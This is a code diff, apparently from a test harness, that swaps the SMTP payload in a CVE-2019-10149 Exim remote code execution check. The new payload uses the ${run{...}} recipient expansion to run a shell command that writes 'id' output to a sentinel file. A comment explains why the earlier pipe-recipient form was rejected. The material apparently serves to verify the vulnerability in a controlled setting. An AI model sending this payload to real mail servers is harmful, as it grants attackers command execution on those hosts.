@@ -338,9 +338,14 @@ sleep 400 & wait $!
 P7_TCP_ON = b"tcp-on 25"
 P7_PROBE_SMTP = (b"EHLO p7\r\nMAIL FROM:<a@sovereign.p7>\r\n"
                  b"RCPT TO:<probe@sovereign.p7>\r\nDATA\r\n\r\n.\r\nQUIT\r\n")
-# The classic pipe-address recipient (bare address form, as published).
-P7_EXPLOIT_SMTP = (b"MAIL FROM:<a@sovereign.p7>\r\n"
-                   b"RCPT TO:|/bin/sh -c id>/scratch/rce-sentinel\r\n"
+# The canonical CVE-2019-10149 recipient (as published by Qualys): exim
+# expands ${...} inside a recipient address while routing it, so ${run}
+# executes the command during the daemon's own delivery. Run 50698965618:
+# the bare-pipe form is rejected 501 'missing or malformed local part' —
+# exim 4 does not parse pipe recipients with spaces on the wire. The '\t'
+# escapes are exim expansion escapes; raw tabs would break the SMTP line.
+P7_EXPLOIT_SMTP = (b"MAIL FROM:<a@b>\r\n"
+                   b"RCPT TO:<${run{/bin/sh\t-c\t\"id>/scratch/rce-sentinel\"}}>\r\n"
                    b"DATA\r\n\r\n.\r\nQUIT\r\n")
 P7_COND = (b"""primary_hostname = sovereign.p7
 domainlist local_domains = @ : localhost
